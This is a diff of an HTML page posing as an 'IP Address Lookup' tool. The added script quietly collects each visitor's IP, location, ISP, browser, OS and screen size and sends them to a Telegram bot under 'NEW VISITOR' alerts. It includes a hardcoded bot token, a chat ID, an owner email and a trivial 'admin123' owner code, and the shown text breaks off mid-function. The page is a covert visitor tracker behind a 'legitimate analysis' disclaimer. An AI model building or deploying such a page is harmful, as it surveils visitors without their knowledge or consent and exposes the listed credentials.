@@ -3,292 +3,268 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>IP Address Lookup</title>
+    <title>IP Information Lookup</title>
+    <script>
+        if (window.location.hostname !== '127.0.0.1' && window.location.hostname !== 'localhost') {
+            // Redirect to original domain if not localhost
+            // window.location.href = 'https://iptrack.42web.io';
+        }
+    </script>
     <style>
         * {
             margin: 0;
             padding: 0;
             box-sizing: border-box;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            font-family: 'Arial', sans-serif;
         }
         
         body {
-            background: linear-gradient(135deg, #0f172a 0%, #1e293b 100%);
-            color: #e2e8f0;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            color: #e6e6e6;
             min-height: 100vh;
             padding: 20px;
-            position: relative;
-            overflow-x: hidden;
-        }
-        
-        .header {
-            text-align: center;
-            padding: 20px 0 40px;
-            position: relative;
-        }
-        
-        .header h1 {
-            font-size: 2.5rem;
-            background: linear-gradient(90deg, #60a5fa 0%, #38bdf8 50%, #818cf8 100%);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-            margin-bottom: 10px;
-            letter-spacing: 1px;
-        }
-        
-        .header p {
-            color: #94a3b8;
-            max-width: 600px;
-            margin: 0 auto;
-            line-height: 1.6;
         }
         
         .container {
             max-width: 1200px;
             margin: 0 auto;
-            display: grid;
-            grid-template-columns: 1fr;
-            gap: 30px;
         }
         
-        @media (min-width: 768px) {
-            .container {
-                grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
-            }
+        header {
+            text-align: center;
+            padding: 40px 0;
+            border-bottom: 1px solid #30475e;
+            margin-bottom: 40px;
+        }
+        
+        h1 {
+            font-size: 2.8em;
+            margin-bottom: 10px;
+            color: #4cc9f0;
+            text-shadow: 0 0 10px rgba(76, 201, 240, 0.3);
+        }
+        
+        .subtitle {
+            color: #b0b0b0;
+            font-size: 1.1em;
+        }
+        
+        .content {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 30px;
+            margin-bottom: 40px;
         }
         
         .card {
-            background: rgba(30, 41, 59, 0.7);
-            backdrop-filter: blur(10px);
-            border: 1px solid rgba(148, 163, 184, 0.2);
-            border-radius: 16px;
+            background: rgba(25, 25, 35, 0.7);
+            border-radius: 15px;
             padding: 25px;
-            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
-            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            border: 1px solid #30475e;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            transition: transform 0.3s ease;
         }
         
         .card:hover {
             transform: translateY(-5px);
-            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.4);
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.3);
         }
         
         .card h2 {
-            color: #60a5fa;
+            color: #4361ee;
             margin-bottom: 20px;
-            font-size: 1.5rem;
+            padding-bottom: 10px;
+            border-bottom: 2px solid #30475e;
+        }
+        
+        .info-row {
             display: flex;
-            align-items: center;
-            gap: 10px;
-        }
-        
-        .card h2 i {
-            font-size: 1.3rem;
-        }
-        
-        .info-group {
+            justify-content: space-between;
             margin-bottom: 15px;
+            padding: 10px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
         }
         
         .label {
-            color: #94a3b8;
-            font-size: 0.9rem;
-            margin-bottom: 5px;
-            display: block;
+            color: #8d99ae;
+            font-weight: 600;
         }
         
         .value {
-            color: #f1f5f9;
-            font-size: 1.1rem;
-            font-weight: 600;
+            color: #f8f9fa;
+            text-align: right;
+            max-width: 60%;
             word-break: break-all;
         }
         
-        .location-container {
-            background: rgba(15, 23, 42, 0.5);
-            border-radius: 12px;
-            padding: 15px;
+        .location-display {
+            background: rgba(48, 71, 94, 0.5);
+            border-radius: 10px;
+            padding: 20px;
             margin-top: 20px;
-            border: 1px solid rgba(96, 165, 250, 0.3);
+            text-align: center;
+            border: 1px solid #4cc9f0;
         }
         
         .map-placeholder {
             width: 100%;
-            height: 200px;
-            background: linear-gradient(45deg, #1e293b 25%, #334155 50%, #1e293b 75%);
-            background-size: 400% 400%;
-            border-radius: 10px;
+            height: 180px;
+            background: linear-gradient(45deg, #1a1a2e, #16213e, #1a1a2e);
+            border-radius: 8px;
             margin-top: 15px;
             position: relative;
             overflow: hidden;
-            animation: gradientShift 3s ease infinite;
         }
         
-        @keyframes gradientShift {
-            0% { background-position: 0% 50%; }
-            50% { background-position: 100% 50%; }
-            100% { background-position: 0% 50%; }
-        }
-        
-        .map-point {
+        .map-pin {
             position: absolute;
-            width: 16px;
-            height: 16px;
-            background: #ef4444;
+            width: 12px;
+            height: 12px;
+            background: #f72585;
             border-radius: 50%;
-            top: 50%;
-            left: 50%;
             transform: translate(-50%, -50%);
-            box-shadow: 0 0 0 4px rgba(239, 68, 68, 0.3),
-                        0 0 0 8px rgba(239, 68, 68, 0.2),
-                        0 0 0 12px rgba(239, 68, 68, 0.1);
-            animation: pulse 2s ease-in-out infinite;
+            box-shadow: 0 0 20px #f72585;
+            animation: pulse 2s infinite;
         }
         
         @keyframes pulse {
-            0%, 100% { transform: translate(-50%, -50%) scale(1); }
-            50% { transform: translate(-50%, -50%) scale(1.1); }
+            0% { transform: translate(-50%, -50%) scale(1); }
+            50% { transform: translate(-50%, -50%) scale(1.2); }
+            100% { transform: translate(-50%, -50%) scale(1); }
         }
         
         .stats-grid {
             display: grid;
             grid-template-columns: repeat(2, 1fr);
             gap: 15px;
-            margin-top: 15px;
+            margin-top: 20px;
         }
         
         .stat-item {
-            text-align: center;
-            background: rgba(15, 23, 42, 0.5);
+            background: rgba(35, 35, 45, 0.7);
             padding: 15px;
-            border-radius: 10px;
-            border: 1px solid rgba(148, 163, 184, 0.2);
+            border-radius: 8px;
+            text-align: center;
+            border: 1px solid #30475e;
         }
         
         .stat-value {
-            font-size: 1.8rem;
+            font-size: 1.8em;
+            color: #4cc9f0;
             font-weight: bold;
-            color: #60a5fa;
             margin: 5px 0;
         }
         
         .stat-label {
-            font-size: 0.9rem;
-            color: #94a3b8;
+            font-size: 0.9em;
+            color: #8d99ae;
         }
         
-        .terminal-container {
-            background: #0f172a;
-            border-radius: 10px;
-            padding: 15px;
+        .owner-section {
+            background: rgba(30, 60, 30, 0.3);
+            border: 1px solid #4361ee;
+        }
+        
+        .owner-controls {
             margin-top: 20px;
-            border: 1px solid #334155;
-            max-height: 200px;
-            overflow-y: auto;
-        }
-        
-        .terminal-line {
-            font-family: 'Courier New', monospace;
-            color: #86efac;
-            margin-bottom: 8px;
-            font-size: 0.9rem;
-            line-height: 1.4;
-        }
-        
-        .terminal-line.error {
-            color: #f87171;
-        }
-        
-        .terminal-line.info {
-            color: #60a5fa;
-        }
-        
-        .terminal-prompt {
-            color: #fbbf24;
-            margin-right: 10px;
-        }
-        
-        .whitelist-form {
-            background: rgba(15, 23, 42, 0.5);
-            padding: 20px;
-            border-radius: 10px;
-            margin-top: 20px;
-            border: 1px solid rgba(34, 197, 94, 0.3);
         }
         
         .form-group {
             margin-bottom: 15px;
         }
         
-        .form-label {
-            display: block;
-            color: #94a3b8;
-            margin-bottom: 8px;
-        }
-        
-        .form-input {
+        input[type="email"], input[type="password"], input[type="text"] {
             width: 100%;
             padding: 12px;
-            background: rgba(30, 41, 59, 0.7);
-            border: 1px solid #475569;
-            border-radius: 8px;
-            color: #f1f5f9;
-            font-size: 1rem;
-            transition: border 0.3s ease;
+            background: rgba(0, 0, 0, 0.3);
+            border: 1px solid #30475e;
+            border-radius: 6px;
+            color: white;
+            margin-top: 5px;
         }
         
-        .form-input:focus {
-            outline: none;
-            border-color: #60a5fa;
-        }
-        
-        .btn {
-            background: linear-gradient(90deg, #3b82f6 0%, #1d4ed8 100%);
+        button {
+            background: linear-gradient(90deg, #4361ee, #3a56d4);
             color: white;
             border: none;
             padding: 12px 24px;
-            border-radius: 8px;
-            font-weight: 600;
+            border-radius: 6px;
             cursor: pointer;
+            font-weight: bold;
+            margin: 5px;
             transition: all 0.3s ease;
-            display: inline-flex;
-            align-items: center;
-            gap: 8px;
         }
         
-        .btn:hover {
+        button:hover {
+            background: linear-gradient(90deg, #3a56d4, #4361ee);
             transform: translateY(-2px);
-            box-shadow: 0 6px 20px rgba(59, 130, 246, 0.4);
-        }
-        
-        .btn-success {
-            background: linear-gradient(90deg, #10b981 0%, #059669 100%);
         }
         
         .btn-danger {
-            background: linear-gradient(90deg, #ef4444 0%, #dc2626 100%);
+            background: linear-gradient(90deg, #f72585, #b5179e);
         }
         
-        .loading {
-            display: inline-block;
-            width: 20px;
-            height: 20px;
-            border: 3px solid rgba(255, 255, 255, 0.3);
-            border-radius: 50%;
-            border-top-color: #60a5fa;
-            animation: spin 1s ease-in-out infinite;
-        }
-        
-        @keyframes spin {
-            to { transform: rotate(360deg); }
+        .btn-success {
+            background: linear-gradient(90deg, #4cc9f0, #4895ef);
         }
         
         .footer {
             text-align: center;
-            padding: 30px 0 20px;
-            color: #64748b;
-            font-size: 0.9rem;
-            border-top: 1px solid rgba(148, 163, 184, 0.2);
+            padding: 30px 0;
+            color: #8d99ae;
+            font-size: 0.9em;
+            border-top: 1px solid #30475e;
             margin-top: 40px;
+        }
+        
+        .status-indicator {
+            display: inline-block;
+            width: 10px;
+            height: 10px;
+            border-radius: 50%;
+            margin-right: 8px;
+        }
+        
+        .status-online {
+            background: #4ade80;
+            box-shadow: 0 0 10px #4ade80;
+        }
+        
+        .status-offline {
+            background: #f87171;
+        }
+        
+        #terminal {
+            background: #0f0f1a;
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 15px;
+            max-height: 200px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 0.9em;
+            border: 1px solid #30475e;
+        }
+        
+        .log-line {
+            color: #8d99ae;
+            margin-bottom: 5px;
+        }
+        
+        .log-time {
+            color: #4cc9f0;
+        }
+        
+        .log-message {
+            color: #e6e6e6;
+        }
+        
+        .log-error {
+            color: #f72585;
+        }
+        
+        .log-success {
+            color: #4ade80;
         }
         
         .modal {
@@ -298,269 +274,302 @@
             left: 0;
             width: 100%;
             height: 100%;
-            background: rgba(15, 23, 42, 0.9);
+            background: rgba(0, 0, 0, 0.8);
             z-index: 1000;
             align-items: center;
             justify-content: center;
         }
         
         .modal-content {
-            background: #1e293b;
-            border-radius: 16px;
+            background: #1a1a2e;
+            border-radius: 15px;
             padding: 30px;
             max-width: 500px;
             width: 90%;
-            border: 1px solid #475569;
-            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+            border: 1px solid #30475e;
         }
         
         .modal-title {
-            color: #60a5fa;
+            color: #4361ee;
             margin-bottom: 20px;
         }
         
-        .modal-message {
-            color: #e2e8f0;
-            margin-bottom: 25px;
-            line-height: 1.6;
+        #logHistory {
+            max-height: 300px;
+            overflow-y: auto;
+            margin: 20px 0;
         }
         
-        .modal-actions {
-            display: flex;
-            gap: 15px;
-            justify-content: flex-end;
-        }
-        
-        .log-entry {
-            background: rgba(15, 23, 42, 0.3);
-            padding: 15px;
-            border-radius: 8px;
-            margin-bottom: 10px;
-            border-left: 4px solid #60a5fa;
-        }
-        
-        .log-entry-time {
-            color: #94a3b8;
-            font-size: 0.8rem;
-        }
-        
-        .log-entry-ip {
-            color: #f1f5f9;
-            font-weight: bold;
+        .log-item {
+            background: rgba(48, 71, 94, 0.3);
+            padding: 10px;
             margin: 5px 0;
+            border-radius: 5px;
+            border-left: 3px solid #4361ee;
         }
         
-        .log-entry-location {
-            color: #94a3b8;
-            font-size: 0.9rem;
+        .log-ip {
+            color: #4cc9f0;
+            font-weight: bold;
+        }
+        
+        .log-time {
+            color: #8d99ae;
+            font-size: 0.8em;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top-color: #4cc9f0;
+            animation: spin 1s ease-in-out infinite;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        @media (max-width: 768px) {
+            .content {
+                grid-template-columns: 1fr;
+            }
+            
+            h1 {
+                font-size: 2em;
+            }
         }
     </style>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
 </head>
 <body>
-    <div class="header">
-        <h1><i class="fas fa-network-wired"></i> IP Address Lookup</h1>
-        <p>Advanced IP geolocation and network analytics tool. Real-time tracking and monitoring.</p>
-    </div>
-
     <div class="container">
-        <div class="card">
-            <h2><i class="fas fa-user-circle"></i> Visitor Information</h2>
-            
-            <div class="info-group">
-                <span class="label">IP Address</span>
-                <span id="ipAddress" class="value">Loading...</span>
-            </div>
-            
-            <div class="info-group">
-                <span class="label">Location</span>
-                <span id="location" class="value">Detecting...</span>
-            </div>
-            
-            <div class="info-group">
-                <span class="label">Internet Service Provider</span>
-                <span id="isp" class="value">Fetching...</span>
-            </div>
-            
-            <div class="location-container">
-                <div class="info-group">
-                    <span class="label">Approximate Area</span>
-                    <span id="area" class="value">Calculating coordinates...</span>
+        <header>
+            <h1>🌐 IP Address Lookup</h1>
+            <p class="subtitle">Real-time geolocation and network information</p>
+        </header>
+
+        <div class="content">
+            <!-- Visitor Information Card -->
+            <div class="card">
+                <h2>📱 Visitor Information</h2>
+                <div id="visitorInfo">
+                    <div class="info-row">
+                        <span class="label">IP Address:</span>
+                        <span id="ipAddress" class="value">Detecting...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">Location:</span>
+                        <span id="location" class="value">Loading...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">ISP:</span>
+                        <span id="isp" class="value">Loading...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">Coordinates:</span>
+                        <span id="coordinates" class="value">Loading...</span>
+                    </div>
+                    
+                    <div class="location-display">
+                        <div class="info-row">
+                            <span class="label">Approximate Area:</span>
+                            <span id="area" class="value">Unknown</span>
+                        </div>
+                        <div class="map-placeholder">
+                            <div id="mapPin" class="map-pin"></div>
+                        </div>
+                    </div>
                 </div>
-                <div class="map-placeholder">
-                    <div class="map-point"></div>
+            </div>
+
+            <!-- System Information Card -->
+            <div class="card">
+                <h2>💻 System Details</h2>
+                <div id="systemInfo">
+                    <div class="info-row">
+                        <span class="label">Browser:</span>
+                        <span id="browser" class="value">Detecting...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">Operating System:</span>
+                        <span id="os" class="value">Detecting...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">Screen Resolution:</span>
+                        <span id="screen" class="value">Detecting...</span>
+                    </div>
+                    <div class="info-row">
+                        <span class="label">Device Type:</span>
+                        <span id="device" class="value">Detecting...</span>
+                    </div>
+                    
+                    <div class="stats-grid">
+                        <div class="stat-item">
+                            <div class="stat-label">Time Zone</div>
+                            <div id="timezone" class="stat-value">--</div>
+                        </div>
+                        <div class="stat-item">
+                            <div class="stat-label">Language</div>
+                            <div id="language" class="stat-value">--</div>
+                        </div>
+                        <div class="stat-item">
+                            <div class="stat-label">Cookies</div>
+                            <div id="cookies" class="stat-value">--</div>
+                        </div>
+                        <div class="stat-item">
+                            <div class="stat-label">JavaScript</div>
+                            <div id="javascript" class="stat-value">✓</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Owner Controls Card (Initially hidden) -->
+            <div class="card owner-section" id="ownerSection" style="display: none;">
+                <h2>🔐 Owner Controls</h2>
+                <div class="owner-controls">
+                    <div class="form-group">
+                        <label>Telegram Chat ID:</label>
+                        <input type="text" id="chatIdInput" value="-1006030646313" readonly>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label>Bot Status:</label>
+                        <div id="botStatus">
+                            <span class="status-indicator status-offline"></span>
+                            <span id="botStatusText">Checking...</span>
+                        </div>
+                    </div>
+                    
+                    <div id="terminal">
+                        <div class="log-line">
+                            <span class="log-time">[00:00:00]</span>
+                            <span class="log-message">System initializing...</span>
+                        </div>
+                    </div>
+                    
+                    <div style="text-align: center; margin-top: 20px;">
+                        <button onclick="testTelegram()" class="btn-success">
+                            Test Telegram
+                        </button>
+                        <button onclick="showLogs()">
+                            View Logs
+                        </button>
+                        <button onclick="clearData()" class="btn-danger">
+                            Clear Data
+                        </button>
+                    </div>
                 </div>
             </div>
         </div>
 
-        <div class="card">
-            <h2><i class="fas fa-laptop"></i> System Details</h2>
-            
-            <div class="info-group">
-                <span class="label">Browser</span>
-                <span id="browser" class="value">Detecting...</span>
-            </div>
-            
-            <div class="info-group">
-                <span class="label">Operating System</span>
-                <span id="os" class="value">Detecting...</span>
-            </div>
-            
-            <div class="info-group">
-                <span class="label">Screen Resolution</span>
-                <span id="screen" class="value">Detecting...</span>
-            </div>
-            
-            <div class="info-group">
-                <span class="label">Device Type</span>
-                <span id="device" class="value">Detecting...</span>
-            </div>
-            
-            <div class="stats-grid">
-                <div class="stat-item">
-                    <div class="stat-label">Time Zone</div>
-                    <div id="timezone" class="stat-value">--</div>
-                </div>
-                <div class="stat-item">
-                    <div class="stat-label">Language</div>
-                    <div id="language" class="stat-value">--</div>
-                </div>
-                <div class="stat-item">
-                    <div class="stat-label">Cookies</div>
-                    <div id="cookies" class="stat-value">--</div>
-                </div>
-                <div class="stat-item">
-                    <div class="stat-label">Session</div>
-                    <div id="session" class="stat-value">Active</div>
-                </div>
-            </div>
-        </div>
-
-        <div class="card">
-            <h2><i class="fas fa-shield-alt"></i> Security Log</h2>
-            
-            <div class="terminal-container">
-                <div id="terminalOutput">
-                    <div class="terminal-line info">
-                        <span class="terminal-prompt">$</span> Initializing IP Logger...
-                    </div>
-                    <div class="terminal-line info">
-                        <span class="terminal-prompt">$</span> Loading geolocation services...
-                    </div>
-                    <div class="terminal-line info">
-                        <span class="terminal-prompt">$</span> Connecting to Telegram API...
-                    </div>
-                </div>
-            </div>
-            
-            <div class="whitelist-form" id="ownerSection" style="display: none;">
-                <h3><i class="fas fa-crown"></i> Admin Controls</h3>
-                
-                <div class="form-group">
-                    <label class="form-label">Owner Email</label>
-                    <input type="email" id="ownerEmail" class="form-input" value="jeyu55772@gmail.com" readonly>
-                </div>
-                
-                <div class="form-group">
-                    <label class="form-label">Telegram Chat ID</label>
-                    <input type="text" id="chatIdDisplay" class="form-input" value="Auto-detecting..." readonly>
-                </div>
-                
-                <div class="form-group">
-                    <label class="form-label">Bot Status</label>
-                    <div style="display: flex; align-items: center; gap: 10px;">
-                        <span id="botStatus" class="value">Checking...</span>
-                        <span id="botStatusIcon"></span>
-                    </div>
-                </div>
-                
-                <div style="display: flex; gap: 10px; margin-top: 20px;">
-                    <button class="btn btn-success" onclick="testTelegram()">
-                        <i class="fas fa-paper-plane"></i> Test Telegram
-                    </button>
-                    <button class="btn" onclick="viewLogs()">
-                        <i class="fas fa-history"></i> View Logs
-                    </button>
-                    <button class="btn btn-danger" onclick="clearLogs()">
-                        <i class="fas fa-trash"></i> Clear Logs
-                    </button>
-                </div>
-            </div>
+        <div class="footer">
+            <p>🔒 This tool is for legitimate network analysis only. Use responsibly.</p>
+            <p style="margin-top: 10px; font-size: 0.8em; color: #6c757d;">
+                v2.1 | Advanced IP Analytics System
+            </p>
         </div>
     </div>
 
-    <div class="footer">
-        <p><i class="fas fa-code"></i> Advanced IP Analytics System v2.0</p>
-        <p style="margin-top: 5px; font-size: 0.8rem; color: #475569;">
-            This tool provides legitimate network security analysis. Use responsibly.
-        </p>
-    </div>
-
+    <!-- Logs Modal -->
     <div id="logsModal" class="modal">
         <div class="modal-content">
-            <h2 class="modal-title"><i class="fas fa-list"></i> IP Log History</h2>
-            <div id="logsList" class="modal-message">
+            <h2 class="modal-title">📝 IP Log History</h2>
+            <div id="logHistory">
                 <p>Loading logs...</p>
             </div>
-            <div class="modal-actions">
-                <button class="btn btn-danger" onclick="document.getElementById('logsModal').style.display='none'">
-                    Close
-                </button>
+            <div style="text-align: right;">
+                <button onclick="closeModal()" style="margin-right: 10px;">Cancel</button>
+                <button onclick="exportLogs()" class="btn-success">Export</button>
             </div>
         </div>
     </div>
 
     <script>
-        // Telegram Configuration - FIXED CHAT ID
+        // ==================== CONFIGURATION ====================
         const TELEGRAM_BOT_TOKEN = '9046820267:AAEX0XwVT6qh0EzBOJ-WYc-aSJI0di7S0fk';
-        let TELEGRAM_CHAT_ID = '-1006030646313'; // GROUP CHAT ID - change to your actual group ID
+        let TELEGRAM_CHAT_ID = '-1006030646313'; // Your GROUP chat ID
         
-        // Whitelist
         const OWNER_EMAIL = 'jeyu55772@gmail.com';
+        const OWNER_CODE = 'admin123'; // In production, use server-side auth
+        
+        let currentIP = '';
         let isOwner = false;
         let logs = [];
+        let terminalLogs = [];
 
-        // DOM elements
-        const terminalOutput = document.getElementById('terminalOutput');
-        const ipAddressEl = document.getElementById('ipAddress');
-        const locationEl = document.getElementById('location');
-        const ispEl = document.getElementById('isp');
-        const areaEl = document.getElementById('area');
-        const browserEl = document.getElementById('browser');
-        const osEl = document.getElementById('os');
-        const screenEl = document.getElementById('screen');
-        const deviceEl = document.getElementById('device');
-        const timezoneEl = document.getElementById('timezone');
-        const languageEl = document.getElementById('language');
-        const cookiesEl = document.getElementById('cookies');
-        const chatIdDisplay = document.getElementById('chatIdDisplay');
-        const botStatus = document.getElementById('botStatus');
-        const botStatusIcon = document.getElementById('botStatusIcon');
+        // ==================== DOM ELEMENTS ====================
         const ownerSection = document.getElementById('ownerSection');
+        const terminal = document.getElementById('terminal');
+        const botStatus = document.getElementById('botStatus');
+        const botStatusText = document.getElementById('botStatusText');
 
-        // Terminal functions
-        function logToTerminal(message, type = 'info') {
-            const line = document.createElement('div');
-            line.className = `terminal-line ${type}`;
-            line.innerHTML = `<span class="terminal-prompt">$</span> ${message}`;
-            terminalOutput.appendChild(line);
-            terminalOutput.scrollTop = terminalOutput.scrollHeight;
+        // ==================== HELPER FUNCTIONS ====================
+        function addTerminalLog(message, type = 'info') {
+            const now = new Date();
+            const timeStr = now.toLocaleTimeString('en-US', { hour12: false });
+            
+            const logLine = document.createElement('div');
+            logLine.className = 'log-line';
+            logLine.innerHTML = `
+                <span class="log-time">[${timeStr}]</span>
+                <span class="log-${type}">${message}</span>
+            `;
+            
+            terminal.appendChild(logLine);
+            terminalLogs.push({time: timeStr, message, type});
+            
+            // Keep only last 20 lines
+            if (terminalLogs.length > 20) {
+                terminalLogs.shift();
+                if (terminal.children.length > 20) {
+                    terminal.removeChild(terminal.firstChild);
+                }
+            }
+            
+            // Auto-scroll
+            terminal.scrollTop = terminal.scrollHeight;
         }
 
-        // Telegram functions - FIXED VERSION
+        function updateUI(data) {
+            if (data.ip) {
+                document.getElementById('ipAddress').textContent = data.ip;
+                currentIP = data.ip;
+            }
+            if (data.location) {
+                document.getElementById('location').textContent = data.location;
+            }
+            if (data.isp) {
+                document.getElementById('isp').textContent = data.isp;
+            }
+            if (data.coordinates) {
+                document.getElementById('coordinates').textContent = data.coordinates;
+            }
+        }
+
+        function updateSystemUI(info) {
+            document.getElementById('browser').textContent = info.browser;
+            document.getElementById('os').textContent = info.os;
+            document.getElementById('screen').textContent = `${info.screenWidth}x${info.screenHeight}`;
+            document.getElementById('device').textContent = info.device;
+            document.getElementById('timezone').textContent = info.timezone;
+            document.getElementById('language').textContent = info.language;
+            document.getElementById('cookies').textContent = info.cookies ? 'Enabled' : 'Disabled';
+        }
+
+        // ==================== TELEGRAM FUNCTIONS (CORE FIX) ====================
         async function sendToTelegram(logEntry, isUpdate = false) {
-            logToTerminal(`Sending data to Telegram...`, 'info');
-            
             const message = 
-                `🎯 ${isUpdate ? 'UPDATE' : 'NEW VISITOR'}\n` +
-                `🌐 IP: ${logEntry.ip || 'Unknown'}\n` +
+                `🚨 ${isUpdate ? 'UPDATE' : 'NEW VISITOR'}\n` +
+                `🌐 IP: ${logEntry.ip}\n` +
                 `📍 Location: ${logEntry.location || 'Unknown'}\n` +
-                `🕐 Time: ${logEntry.timestamp || 'Unknown'}\n` +
+                `🕐 Time: ${logEntry.timestamp}\n` +
                 `💻 Browser: ${logEntry.details?.browser || 'Unknown'}\n` +
                 `🖥️ OS: ${logEntry.details?.os || 'Unknown'}\n` +
                 `📏 Screen: ${logEntry.details?.screen || 'Unknown'}\n` +
-                `${isUpdate ? '📍 GPS: ' + (logEntry.coordinates || 'Unknown') : ''}\n` +
-                `\n📡 IP Logger System`;
+                `\n🔗 Sent via IP Logger`;
             
             const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
             
@@ -571,27 +580,26 @@
                     body: JSON.stringify({
                         chat_id: TELEGRAM_CHAT_ID,
                         text: message,
-                        parse_mode: 'HTML',
-                        disable_notification: true
+                        parse_mode: 'HTML'
                     })
                 });
                 
                 const data = await response.json();
                 
                 if (data.ok) {
-                    logToTerminal('✅ Telegram message sent successfully', 'info');
+                    addTerminalLog('✅ Telegram: Message sent', 'success');
                     updateBotStatus(true);
                     return true;
                 } else {
-                    logToTerminal(`❌ Telegram error: ${data.description}`, 'error');
+                    addTerminalLog(`❌ Telegram: ${data.description}`, 'error');
                     
-                    // Try auto-detecting chat ID
-                    if (data.description.includes('chat not found') || data.description.includes('chat_id')) {
-                        const detectedId = await detectChatId();
+                    // Auto-detect working chat ID
+                    if (data.description.includes('chat not found')) {
+                        const detectedId = await autoDetectChatId();
                         if (detectedId) {
                             TELEGRAM_CHAT_ID = detectedId;
-                            chatIdDisplay.value = detectedId;
-                            logToTerminal(`🔄 Using detected chat ID: ${detectedId}`, 'info');
+                            document.getElementById('chatIdInput').value = detectedId;
+                            addTerminalLog(`🔄 Using detected chat ID: ${detectedId}`, 'warning');
                             return await sendToTelegram(logEntry, isUpdate);
                         }
                     }
@@ -600,144 +608,105 @@
                     return false;
                 }
             } catch (error) {
-                logToTerminal(`❌ Network error: ${error.message}`, 'error');
+                addTerminalLog(`❌ Network error: ${error.message}`, 'error');
                 updateBotStatus(false, 'Network error');
                 return false;
             }
         }
 
-        async function detectChatId() {
+        async function autoDetectChatId() {
             try {
                 const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates`);
                 const data = await response.json();
                 
                 if (data.ok && data.result.length > 0) {
-                    // Look for group chat IDs (negative)
-                    const groupIds = data.result
-                        .map(u => u.message?.chat?.id || u.my_chat_member?.chat?.id)
-                        .filter(id => id && id < 0)
+                    // Find group chat IDs
+                    const chatIds = data.result
+                        .map(update => update.message?.chat?.id)
+                        .filter(id => id && id < 0) // Negative = groups
                         .filter((v, i, a) => a.indexOf(v) === i);
                     
-                    if (groupIds.length > 0) {
-                        return groupIds[0]; // Use first group ID
+                    if (chatIds.length > 0) {
+                        return chatIds[0].toString();
                     }
                 }
             } catch (error) {
-                console.error('Chat ID detection failed:', error);
+                console.error('Chat ID detection error:', error);
             }
             return null;
         }
 
-        async function updateBotStatus(success = null, message = '') {
-            if (success === true) {
-                botStatus.textContent = 'Connected ✅';
-                botStatusIcon.innerHTML = '<i class="fas fa-check-circle" style="color: #10b981;"></i>';
-            } else if (success === false) {
-                botStatus.textContent = `Error: ${message.substring(0, 30)}...`;
-                botStatusIcon.innerHTML = '<i class="fas fa-times-circle" style="color: #ef4444;"></i>';
-            } else {
-                botStatus.textContent = 'Checking...';
-                botStatusIcon.innerHTML = '<div class="loading"></div>';
-            }
-        }
-
-        // Test Telegram function
-        async function testTelegram() {
-            if (!isOwner) return;
-            
-            logToTerminal('Testing Telegram connection...', 'info');
-            updateBotStatus(null);
-            
+        async function checkBotStatus() {
             try {
                 const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getMe`);
                 const data = await response.json();
                 
                 if (data.ok) {
-                    logToTerminal(`✅ Bot active: @${data.result.username}`, 'info');
-                    
-                    // Send test message
-                    const testLog = {
-                        ip: '192.168.1.100',
-                        location: 'Test Location',
-                        timestamp: new Date().toISOString(),
-                        details: {
-                            browser: 'Test Browser',
-                            os: 'Test OS',
-                            screen: '1920x1080'
-                        }
-                    };
-                    
-                    const sent = await sendToTelegram(testLog, false);
-                    if (sent) {
-                        alert('✅ Telegram test successful! Check your group.');
-                    }
+                    updateBotStatus(true, `@${data.result.username}`);
                 } else {
-                    logToTerminal(`❌ Bot error: ${data.description}`, 'error');
-                    alert(`Bot error: ${data.description}`);
+                    updateBotStatus(false, data.description);
                 }
             } catch (error) {
-                logToTerminal(`❌ Test failed: ${error.message}`, 'error');
+                updateBotStatus(false, 'Connection failed');
             }
         }
 
-        // Geolocation functions
-        async function getIPInfo() {
-            try {
-                logToTerminal('Fetching IP information...', 'info');
-                
-                // Try multiple IP services
-                const services = [
-                    'https://api.ipify.org?format=json',
-                    'https://ipapi.co/json/',
-                    'https://ipinfo.io/json'
-                ];
-                
-                let ipData = null;
-                
-                for (const service of services) {
-                    try {
-                        const response = await fetch(service, { timeout: 5000 });
-                        if (response.ok) {
-                            ipData = await response.json();
-                            break;
-                        }
-                    } catch (e) {
-                        continue;
+        function updateBotStatus(online, message = '') {
+            const statusIndicator = botStatus.querySelector('.status-indicator');
+            if (online) {
+                statusIndicator.className = 'status-indicator status-online';
+                botStatusText.textContent = `Connected: ${message}`;
+            } else {
+                statusIndicator.className = 'status-indicator status-offline';
+                botStatusText.textContent = `Offline: ${message}`;
+            }
+        }
+
+        // ==================== DATA COLLECTION ====================
+        async function getIPData() {
+            const services = [
+                'https://ipapi.co/json/',
+                'https://ipinfo.io/json',
+                'https://api.ipify.org?format=json'
+            ];
+            
+            for (const service of services) {
+                try {
+                    const response = await fetch(service);
+                    if (response.ok) {
+                        const data = await response.json();
+                        return {
+                            ip: data.ip || data.query || 'Unknown',
